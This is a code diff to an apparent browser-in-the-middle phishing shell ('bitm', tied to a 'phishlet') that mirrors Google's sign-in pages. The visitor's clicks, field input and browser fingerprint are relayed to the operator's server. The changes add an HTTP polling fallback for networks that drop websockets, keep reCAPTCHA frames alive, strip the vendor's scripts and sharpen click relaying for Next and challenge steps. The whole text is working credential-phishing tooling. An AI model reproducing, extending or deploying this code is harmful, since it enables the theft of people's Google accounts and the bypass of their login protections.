@@ -35,15 +35,96 @@ const bitmShellHTML = `<!doctype html>
   "use strict";
   var ov = document.getElementById("__ov"), ovt = document.getElementById("__ovt");
   var cv = document.getElementById("__cv"), ctx = null;
-  var ws, token = null, retry = null, base = null, castOn = false, fails = 0;
+  var ws, token = null, retry = null, base = null, castOn = false, fails = 0, watch = null;
+  // when the network eats websockets the page falls back to polling; input then
+  // goes over POST. Both transports carry the same messages.
+  var mode = "ws", gotAny = false, seq = 0;
+  // <base> points at the vendor, so our own URLs must be absolute
+  var ORIGIN = location.origin;
+  // snapshots are rendered light; declaring it keeps Chrome's auto-dark from
+  // mangling them and matches the remote exactly
+  document.documentElement.style.colorScheme = "light";
 
   function show(msg) { ovt.innerHTML = msg; ov.classList.remove("hide"); }
   function hide() { ov.classList.add("hide"); }
-  function send(o) { if (ws && ws.readyState === 1) { ws.send(JSON.stringify(o)); } }
+  function send(o) {
+    if (mode === "http") {
+      if (!token) { return; }
+      fetch(ORIGIN + "/__bitm/event?t=" + encodeURIComponent(token), {
+        method: "POST", body: JSON.stringify(o), keepalive: true
+      }).catch(function () {});
+      return;
+    }
+    if (ws && ws.readyState === 1) { ws.send(JSON.stringify(o)); }
+  }
 
   try { token = sessionStorage.getItem("bitm"); } catch (e) {}
   var host = location.hostname, parts = host.split(".");
   var wsHost = parts.length > 2 ? "bitm." + parts.slice(1).join(".") : host;
+
+  function sendEnv() {
+    send({ t: "size", w: innerWidth, h: innerHeight });
+    send({
+      t: "env",
+      ua: navigator.userAgent,
+      plat: navigator.platform || "",
+      lang: navigator.language || "en-US",
+      langs: (navigator.languages || []).join(","),
+      tz: (function () { try { return Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (e) { return ""; } })(),
+      sw: screen.width, sh: screen.height, dpr: window.devicePixelRatio || 1,
+      mobile: /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent),
+      brands: (navigator.userAgentData && navigator.userAgentData.brands) || null
+    });
+  }
+
+  function useHTTP() {
+    if (mode === "http") { return; }
+    mode = "http";
+    clearTimeout(watch);
+    try { ws.close(); } catch (e) {}
+    try { sessionStorage.setItem("bitmMode", "http"); } catch (e) {}
+    hide();
+    pollStep();
+  }
+
+  function envQuery() {
+    var e = {
+      ua: navigator.userAgent, plat: navigator.platform || "", lang: navigator.language || "en-US",
+      langs: (navigator.languages || []).join(","),
+      tz: (function () { try { return Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (x) { return ""; } })(),
+      w: innerWidth, h: innerHeight, dpr: window.devicePixelRatio || 1,
+      mobile: /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent) ? "1" : "0"
+    };
+    var o = [];
+    for (var k in e) { o.push(k + "=" + encodeURIComponent(e[k])); }
+    return o.join("&");
+  }
+
+  function pollStep() {
+    var q = token
+      ? "t=" + encodeURIComponent(token) + "&since=" + seq
+      : "p=" + encodeURIComponent(location.pathname + location.search);
+    fetch(ORIGIN + "/__bitm/poll?" + q + "&" + envQuery(), { cache: "no-store" }).then(function (r) {
+      if (r.status === 204) { return null; }
+      if (r.status === 410) { token = null; seq = 0; return null; }
+      if (r.status !== 200) { return null; }
+      return r.json();
+    }).then(function (m) {
+      if (!m) { return; }
+      if (m.t === "hello") {
+        token = m.token;
+        try { sessionStorage.setItem("bitm", token); } catch (e) {}
+        sendEnv();
+      } else if (m.t === "page") {
+        seq = m.s || seq;
+        cast(false);
+        apply(m.h || "", m.u || "");
+        hide();
+      }
+    }).catch(function () {}).then(function () {
+      setTimeout(pollStep, 900);
+    });
+  }
 
   function connect() {
     var proto = location.protocol === "https:" ? "wss://" : "ws://";
@@ -53,25 +134,20 @@ const bitmShellHTML = `<!doctype html>
     ws.binaryType = "arraybuffer";
     ws.onopen = function () {
       fails = 0;
-      send({ t: "size", w: innerWidth, h: innerHeight });
-      send({
-        t: "env",
-        ua: navigator.userAgent,
-        plat: navigator.platform || "",
-        lang: navigator.language || "en-US",
-        langs: (navigator.languages || []).join(","),
-        tz: (function () { try { return Intl.DateTimeFormat().resolvedOptions().timeZone || ""; } catch (e) { return ""; } })(),
-        sw: screen.width, sh: screen.height, dpr: window.devicePixelRatio || 1,
-        mobile: /Mobi|Android|iPhone|iPad/i.test(navigator.userAgent),
-        brands: (navigator.userAgentData && navigator.userAgentData.brands) || null
-      });
+      sendEnv();
+      // an accepted socket that never delivers anything is this network's
+      // signature; do not wait for a close that may never come
+      watch = setTimeout(function () { if (!gotAny) { useHTTP(); } }, 4000);
     };
     ws.onerror = function () {};
     ws.onclose = function (e) {
       console.log("bitm close", e.code, e.reason);
+      if (mode === "http") { return; }
       if (retry) { return; }
       fails++;
-      if (fails >= 5) {
+      // three failures and never a message: this network drops websockets
+      if (!gotAny && fails >= 3) { useHTTP(); return; }
+      if (fails >= 6) {
         show("All sessions are busy right now. Retrying&hellip;");
         retry = setTimeout(function () { retry = null; location.reload(); }, 15000);
         return;
@@ -80,6 +156,8 @@ const bitmShellHTML = `<!doctype html>
       retry = setTimeout(function () { retry = null; connect(); }, 1200);
     };
     ws.onmessage = function (e) {
+      gotAny = true;
+      clearTimeout(watch);
       var m;
       try { m = JSON.parse(e.data); } catch (err) { return; }
       if (m.t === "hello") {
@@ -178,14 +256,30 @@ const bitmShellHTML = `<!doctype html>
     var actKey = (act && act.tagName === "INPUT") ? keyOf(act) : "";
     var actPos = 0;
     try { if (actKey && act.setSelectionRange) { actPos = act.selectionStart || 0; } } catch (e) {}
+
+    // keep already-loaded iframes (recaptcha) instead of reloading them on
+    // every refresh: detach by src and put them back after the rebuild
+    var kept = {};
+    var liveFrames = document.querySelectorAll("iframe[src]");
+    for (var lf = 0; lf < liveFrames.length; lf++) {
+      var lsrc = liveFrames[lf].getAttribute("src");
+      if (!lsrc) { continue; }
+      kept[lsrc] = liveFrames[lf];
+      if (liveFrames[lf].parentNode) { liveFrames[lf].parentNode.removeChild(liveFrames[lf]); }
+    }
     var doc = new DOMParser().parseFromString(html, "text/html");
     if (!doc || !doc.body) { return; }
+
+    // the vendor's scripts must not run here; the viewer is inert by design
+    var junk = doc.querySelectorAll("script, link[as=script], link[rel=modulepreload], meta[http-equiv]");
+    for (var jx = 0; jx < junk.length; jx++) { junk[jx].parentNode.removeChild(junk[jx]); }
 
     var u;
     try { u = new URL(url); } catch (e) { u = new URL(location.href); }
     base = u.origin + "/";
 
     syncAttr(doc.documentElement, document.documentElement, ["lang", "class", "style"]);
+    document.documentElement.style.colorScheme = "light";
 
     var b = document.getElementById("__b");
     if (!b) {
@@ -228,11 +322,22 @@ const bitmShellHTML = `<!doctype html>
     for (var s = 0; s < src.length; s++) {
       document.body.appendChild(document.importNode(src[s], true));
     }
+    var newFrames = document.querySelectorAll("iframe[src]");
+    for (var nf = 0; nf < newFrames.length; nf++) {
+      var o = kept[newFrames[nf].getAttribute("src")];
+      if (o && o.parentNode === null) { newFrames[nf].parentNode.replaceChild(o, newFrames[nf]); }
+    }
     kick();
     if (doc.title) { document.title = doc.title; }
 
     var ins = document.querySelectorAll("input");
     for (var i = 0; i < ins.length; i++) { wireField(ins[i]); }
+    // Material leaves unlabelled duplicate buttons for the inactive step;
+    // without the vendor JS their labels never fill in
+    var ebs = document.querySelectorAll("button");
+    for (var eb = 0; eb < ebs.length; eb++) {
+      if (!(ebs[eb].innerText || "").trim()) { ebs[eb].style.display = "none"; }
+    }
     restore(keep);
     var pf = passField();
     if (pf) { pf.type = revealed ? "text" : "password"; }
@@ -305,26 +410,53 @@ const bitmShellHTML = `<!doctype html>
     return /^(next|sign in|continue|verify)$/i.test((b.innerText || "").trim());
   }
 
+  function hitAct(x, y) {
+    var l = document.querySelectorAll("a,button,[role=button]"), best = null, ba = 0;
+    for (var i = 0; i < l.length; i++) {
+      var r = l[i].getBoundingClientRect();
+      if (!r.width) { continue; }
+      if (x < r.left || x > r.right || y < r.top || y > r.bottom) { continue; }
+      var a = r.width * r.height;
+      if (!best || a < ba) { best = l[i]; ba = a; }
+    }
+    return best;
+  }
+
   document.addEventListener("click", function (e) {
+    var px = e.clientX, py = e.clientY;
+    if (!px && !py) {
+      // keyboard activation and some automation send no coordinates
+      var t0 = e.target.closest ? (e.target.closest("a, button, [role=button]") || e.target) : e.target;
+      if (t0 && t0.getBoundingClientRect) {
+        var r0 = t0.getBoundingClientRect();
+        px = r0.left + r0.width / 2;
+        py = r0.top + r0.height / 2;
+      }
+    }
     var rv = e.target.closest ? e.target.closest("input[type=checkbox], [role=checkbox], label, [jsname=V67aGc]") : null;
     if (rv && toggleReveal(rv)) { e.preventDefault(); return; }
-    var a = e.target.closest ? e.target.closest("a") : null;
-    if (a) { e.preventDefault(); send({ t: "click", x: e.clientX, y: e.clientY }); return; }
-    if (isNext(e.target)) {
+    var act = (e.target.closest ? e.target.closest("a, button, [role=button]") : null) || hitAct(px, py);
+    if (act && isNext(act)) {
       e.preventDefault();
       // challenge pages carry no field; there Next is just a click
       if (!visible("#identifierId, input[type=email]") && !passField()) {
-        send({ t: "click", x: e.clientX, y: e.clientY });
+        send({ t: "el", i: act.id || "", j: act.getAttribute("jsname") || "", tx: (act.innerText || "").trim().slice(0, 40) });
         return;
       }
       submitSoon();
       return;
     }
-    send({ t: "click", x: e.clientX, y: e.clientY });
+    if (act) {
+      // name the element; the two layouts are not pixel identical
+      e.preventDefault();
+      send({ t: "el", i: act.id || "", j: act.getAttribute("jsname") || "", tx: (act.innerText || "").trim().slice(0, 40) });
+      return;
+    }
+    send({ t: "click", x: px, y: py });
     var fr = document.querySelectorAll("iframe");
     for (var i = 0; i < fr.length; i++) {
       var r = fr[i].getBoundingClientRect();
-      if (e.clientX >= r.left && e.clientX <= r.right && e.clientY >= r.top && e.clientY <= r.bottom) {
+      if (px >= r.left && px <= r.right && py >= r.top && py <= r.bottom) {
         send({ t: "tap" });
         break;
       }
@@ -382,7 +514,7 @@ const bitmShellHTML = `<!doctype html>
   var st = null;
   window.addEventListener("resize", function () {
     clearTimeout(st);
-    st = setTimeout(function () { send({ t: "size", w: innerWidth, h: innerHeight }); }, 150);
+    st = setTimeout(function () { sendEnv(); }, 150);
   });
 
   /* ---- fallback screencast ---- */
@@ -414,11 +546,14 @@ const bitmShellHTML = `<!doctype html>
   }
 
   connect();
+  try {
+    if (sessionStorage.getItem("bitmMode") === "http") { setTimeout(useHTTP, 60); }
+  } catch (e) {}
 
   // show the last page we mirrored for this phishlet straight away, so the
   // first paint is Google rather than an empty "Connecting"
   if (!token) {
-    var pv = "/__bitm/preview?p=" + encodeURIComponent(location.pathname);
+    var pv = ORIGIN + "/__bitm/preview?p=" + encodeURIComponent(location.pathname);
     fetch(pv, { cache: "no-store" }).then(function (r) { return r.text(); }).then(function (t) {
       if (!t || shown) { return; }
       try {
